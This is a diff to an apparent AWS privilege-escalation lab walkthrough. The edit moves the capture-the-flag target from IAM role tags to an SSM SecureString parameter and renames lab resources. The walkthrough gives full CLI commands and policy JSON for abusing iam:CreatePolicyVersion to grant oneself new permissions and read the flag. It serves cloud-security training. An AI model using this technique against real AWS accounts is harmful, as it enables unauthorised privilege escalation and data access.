@@ -2,11 +2,11 @@
 
 ## Lab Objective
 
-Learn how to identify and exploit the `iam:CreatePolicyVersion` permission to escalate privileges and retrieve a flag stored as an IAM role tag.
+Learn how to identify and exploit the `iam:CreatePolicyVersion` permission to escalate privileges and retrieve a flag stored as an SSM SecureString parameter.
 
 ## Scenario
 
-You have been provided with access to an entry role with limited permissions. Your goal is to escalate your privileges and retrieve the flag stored as a tag on an IAM role.
+You have been provided with access to an entry role with limited permissions. Your goal is to escalate your privileges and retrieve the flag stored in Parameter Store.
 
 ## Prerequisites
 
@@ -22,7 +22,7 @@ Assume the lab entry role using the role ARN provided by the lab deployment:
 
 ```bash
 # Replace with your specific role ARN from the deployment output
-ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/specter-lab-createpolicyversion-entry"
+ROLE_ARN="arn:aws:iam::ACCOUNT_ID:role/aws-lab-createpolicyversion-entry"
 
 # Assume the role and get temporary credentials
 CREDS=$(aws sts assume-role --role-arn "$ROLE_ARN" --role-session-name lab-session --query 'Credentials.[AccessKeyId,SecretAccessKey,SessionToken]' --output text)
@@ -45,7 +45,7 @@ Expected output:
 {
   "UserId": "AROA...:lab-session",
   "Account": "123456789012",
-  "Arn": "arn:aws:sts::123456789012:assumed-role/specter-lab-createpolicyversion-entry/lab-session"
+  "Arn": "arn:aws:sts::123456789012:assumed-role/aws-lab-createpolicyversion-entry/lab-session"
 }
 ```
 
@@ -107,7 +107,7 @@ Review the policy document. You should see:
       "Action": [
         "iam:CreatePolicyVersion"
       ],
-      "Resource": "arn:aws:iam::*:policy/specter-lab-createpolicyversion-policy"
+      "Resource": "arn:aws:iam::*:policy/aws-lab-createpolicyversion-policy"
     }
   ]
 }
@@ -118,14 +118,11 @@ Review the policy document. You should see:
 ### Step 5: Attempt to Access the Flag (Should Fail)
 
 ```bash
-# Try to list roles
-aws iam list-roles --query 'Roles[?contains(RoleName, `flag`)].RoleName' | jq
-
-# Try to get the flag holder role
-aws iam get-role --role-name specter-lab-createpolicyversion-flag-holder | jq
+# Try to get the lab flag directly
+aws ssm get-parameter --name /aws-labs/aws-lab/createpolicyversion/flag --with-decryption | jq
 ```
 
-Both commands should fail with "AccessDenied" errors.
+The command should fail with an `AccessDenied` error.
 
 ## Exploitation
 
@@ -155,17 +152,19 @@ Create a file named `escalated-policy.json` with the following content:
       "Action": [
         "iam:CreatePolicyVersion"
       ],
-      "Resource": "arn:aws:iam::*:policy/specter-lab-createpolicyversion-policy"
+      "Resource": "arn:aws:iam::*:policy/aws-lab-createpolicyversion-policy"
     },
     {
-      "Sid": "ReadFlagFromRoleTags",
+      "Sid": "ReadFlagFromParameterStore",
       "Effect": "Allow",
       "Action": [
-        "iam:GetRole",
-        "iam:ListRoleTags",
-        "iam:ListRoles"
+        "ssm:GetParameter",
+        "kms:Decrypt"
       ],
-      "Resource": "*"
+      "Resource": [
+        "arn:aws:ssm:us-east-1:ACCOUNT_ID:parameter/aws-labs/aws-lab/createpolicyversion/flag",
+        "arn:aws:kms:us-east-1:ACCOUNT_ID:alias/aws/ssm"
+      ]
     }
   ]
 }
@@ -196,11 +195,8 @@ aws iam get-policy-version --policy-arn $POLICY_ARN --version-id v2 | jq
 Now that you have escalated privileges, retrieve the flag:
 
 ```bash
-# List roles containing "flag"
-aws iam list-roles --query 'Roles[?contains(RoleName, `flag`)].RoleName' | jq
-
-# Get the flag value from the role tags
-aws iam get-role --role-name specter-lab-createpolicyversion-flag-holder --query 'Role.Tags[?Key==`flag`].Value' --output text
+# Get the flag value from Parameter Store
+aws ssm get-parameter --name /aws-labs/aws-lab/createpolicyversion/flag --with-decryption --query 'Parameter.Value' --output text
 ```
 
 Expected output:
@@ -216,11 +212,10 @@ SPECTER:cr34t3_p0l1cy_v3rs10n_pwn3d
 - The `--set-as-default` flag makes the new version immediately active
 - The policy is attached to your user, so you inherit the new permissions instantly
 - No additional authentication or approval is required
-- IAM role tags can contain any data and are readable with `iam:GetRole` or `iam:ListRoleTags` permissions
+- SSM SecureString parameters can be used as flags and are retrievable with `ssm:GetParameter --with-decryption`
 
 ## Additional Resources
 
 - [AWS IAM Policy Versions](https://docs.aws.amazon.com/IAM/latest/UserGuide/access_policies_managed-versioning.html)
 - [Rhino Security Labs: AWS Privilege Escalation Methods](https://rhinosecuritylabs.com/aws/aws-privilege-escalation-methods-mitigation/)
 - [AWS IAM Best Practices](https://docs.aws.amazon.com/IAM/latest/UserGuide/best-practices.html)
-
